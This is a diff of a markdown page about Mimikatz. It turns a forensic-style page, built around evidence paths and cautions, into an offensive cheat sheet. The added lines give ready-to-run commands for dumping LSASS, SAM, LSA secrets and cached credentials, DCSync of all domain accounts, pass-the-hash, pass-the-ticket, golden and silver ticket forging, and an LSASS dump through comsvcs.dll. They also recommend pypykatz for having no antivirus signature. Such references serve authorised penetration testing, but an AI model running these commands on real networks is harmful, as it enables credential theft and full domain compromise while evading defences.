@@ -37,32 +37,29 @@ Mimikatz exposes Windows authentication material through specialized modules. Li
 
 <details open>
 
-<summary>Console and Privilege Context</summary>
+<summary>Setup &amp; Privilege</summary>
 
-{% code title="Inspect available modules" overflow="wrap" %}
-```text
-version
-help
-```
-{% endcode %}
-
-Run from an elevated context; a success message does not bypass LSASS protection.
-
-{% code title="Enable debugging privilege" overflow="wrap" %}
+{% code title="Enable SeDebugPrivilege — required for most mimikatz commands" overflow="wrap" %}
 ```text
 privilege::debug
 ```
 {% endcode %}
 
-{% code title="Record console evidence" overflow="wrap" %}
+{% code title="Elevate to SYSTEM token (if running as admin)" overflow="wrap" %}
 ```text
-log mimikatz-session.log
+token::elevate
 ```
 {% endcode %}
 
-{% code title="Run a short noninteractive sequence" overflow="wrap" %}
-```powershell
-.\mimikatz.exe "version" "exit"
+{% code title="Spawn a cmd.exe with mimikatz privileges" overflow="wrap" %}
+```text
+misc::cmd
+```
+{% endcode %}
+
+{% code title="Log all output to file" overflow="wrap" %}
+```text
+log /userlogfile.txt
 ```
 {% endcode %}
 
@@ -70,40 +67,59 @@ log mimikatz-session.log
 
 <details open>
 
-<summary>Logon Material</summary>
+<summary>Credential Dumping</summary>
 
-Passwords are not guaranteed to exist in memory; results depend on providers and system protections.
-
-{% code title="Inspect logon sessions" overflow="wrap" %}
+{% code title="Dump cleartext passwords and hashes from LSASS memory (WDigest, NTLM, Kerberos)" overflow="wrap" %}
 ```text
 sekurlsa::logonpasswords
 ```
 {% endcode %}
 
-{% code title="Inspect the MSV provider" overflow="wrap" %}
+{% code title="Dump WDigest credentials — cleartext passwords (requires WDigest enabled)" overflow="wrap" %}
 ```text
-sekurlsa::msv
+sekurlsa::wdigest
 ```
 {% endcode %}
 
-{% code title="Inspect Kerberos keys in sessions" overflow="wrap" %}
+{% code title="Dump Kerberos encryption keys (AES, DES, RC4)" overflow="wrap" %}
 ```text
 sekurlsa::ekeys
 ```
 {% endcode %}
 
-Use a dump compatible with the analysis architecture and build.
-
-{% code title="Select an existing LSASS dump" overflow="wrap" %}
+{% code title="Dump Windows Credential Manager passwords" overflow="wrap" %}
 ```text
-sekurlsa::minidump C:\Evidence\lsass.dmp
-sekurlsa::logonpasswords
+sekurlsa::credman
 ```
 {% endcode %}
 
-{% code title="Return to live-process analysis" overflow="wrap" %}
+{% code title="Dump local SAM database hashes (offline — system/sam hives)" overflow="wrap" %}
 ```text
-sekurlsa::process
+lsadump::sam
+```
+{% endcode %}
+
+{% code title="Dump LSA secrets (service account passwords, cached domain creds)" overflow="wrap" %}
+```text
+lsadump::secrets
+```
+{% endcode %}
+
+{% code title="Dump cached domain credentials (DCC2 hashes)" overflow="wrap" %}
+```text
+lsadump::cache
+```
+{% endcode %}
+
+{% code title="DCSync — replicate domain credentials without touching LSASS (requires DA)" overflow="wrap" %}
+```text
+lsadump::dcsync /domain:corp.local /user:Administrator
+```
+{% endcode %}
+
+{% code title="DCSync all domain accounts to CSV" overflow="wrap" %}
+```text
+lsadump::dcsync /domain:corp.local /all /csv
 ```
 {% endcode %}
 
@@ -111,41 +127,47 @@ sekurlsa::process
 
 <details open>
 
-<summary>Kerberos Ticket Handling</summary>
+<summary>Pass-the-Hash</summary>
 
-{% code title="List the current ticket cache" overflow="wrap" %}
+{% code title="Pass-the-Hash — spawn cmd.exe authenticated as target user" overflow="wrap" %}
 ```text
-kerberos::list
+sekurlsa::pth /user:Administrator /domain:corp.local /ntlm:<NTLM_HASH> /run:cmd.exe
 ```
 {% endcode %}
 
-Writes ticket files into the current directory.
+{% code title="Pass-the-Hash to RDP (Restricted Admin mode)" overflow="wrap" %}
+```text
+sekurlsa::pth /user:admin /domain:. /ntlm:<NTLM> /run:"mstsc.exe /restrictedadmin"
+```
+{% endcode %}
 
-{% code title="Export current cached tickets" overflow="wrap" %}
+</details>
+
+<details open>
+
+<summary>Kerberos Attacks</summary>
+
+{% code title="List and export Kerberos tickets from memory" overflow="wrap" %}
 ```text
 kerberos::list /export
 ```
 {% endcode %}
 
-{% code title="Inspect tickets across accessible sessions" overflow="wrap" %}
+{% code title="Pass-the-Ticket — inject Kerberos ticket into current session" overflow="wrap" %}
 ```text
-sekurlsa::tickets
+kerberos::ptt ticket.kirbi
 ```
 {% endcode %}
 
-This changes the active authentication context; the ticket must be valid for the intended service.
-
-{% code title="Import a previously obtained ticket" overflow="wrap" %}
-```text
-kerberos::ptt C:\Evidence\service.kirbi
-```
-{% endcode %}
-
-Removes current tickets and can interrupt existing authenticated connections.
-
-{% code title="Clear the current Kerberos cache" overflow="wrap" %}
+{% code title="Remove all Kerberos tickets from memory" overflow="wrap" %}
 ```text
 kerberos::purge
+```
+{% endcode %}
+
+{% code title="Get current TGT information" overflow="wrap" %}
+```text
+kerberos::tgt
 ```
 {% endcode %}
 
@@ -153,19 +175,53 @@ kerberos::purge
 
 <details open>
 
-<summary>Offline Registry and Credential Files</summary>
+<summary>Golden &amp; Silver Tickets</summary>
 
-{% code title="Inspect offline SAM and SYSTEM hives" overflow="wrap" %}
+{% code title="Create Golden Ticket (requires krbtgt hash) — valid for 10 years, domain admin access" overflow="wrap" %}
 ```text
-lsadump::sam /system:C:\Evidence\SYSTEM /sam:C:\Evidence\SAM
+kerberos::golden /user:Administrator /domain:corp.local /sid:S-1-5-21-... /krbtgt:<NTLM> /ticket:golden.kirbi
 ```
 {% endcode %}
 
-Decryption requires the matching DPAPI master key or a usable current-user context.
-
-{% code title="Inspect an existing credential file" overflow="wrap" %}
+{% code title="Create Silver Ticket (service-specific, harder to detect than Golden)" overflow="wrap" %}
 ```text
-dpapi::cred /in:C:\Evidence\credential.bin
+kerberos::silver /user:Administrator /domain:corp.local /sid:S-1-5-21-... /target:server.corp.local /service:cifs /rc4:<hash> /ticket:silver.kirbi
+```
+{% endcode %}
+
+{% code title="Get krbtgt hash via DCSync for Golden Ticket" overflow="wrap" %}
+```text
+lsadump::dcsync /user:krbtgt  # Get krbtgt hash first
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>LSASS Dump (Offline)</summary>
+
+{% code title="GUI LSASS dump (requires admin, may be blocked by EDR)" overflow="wrap" %}
+```text
+Task Manager → Details → lsass.exe → Create dump file
+```
+{% endcode %}
+
+{% code title="LOLBIN LSASS dump via comsvcs.dll" overflow="wrap" %}
+```text
+rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump (Get-Process lsass).id lsass.dmp full
+```
+{% endcode %}
+
+{% code title="Parse offline LSASS dump file" overflow="wrap" %}
+```text
+mimikatz.exe "sekurlsa::minidump lsass.dmp" "sekurlsa::logonpasswords" exit
+```
+{% endcode %}
+
+{% code title="Parse LSASS dump offline with pypykatz (Python, no AV signature)" overflow="wrap" %}
+```text
+pypykatz lsa minidump lsass.dmp
 ```
 {% endcode %}
 
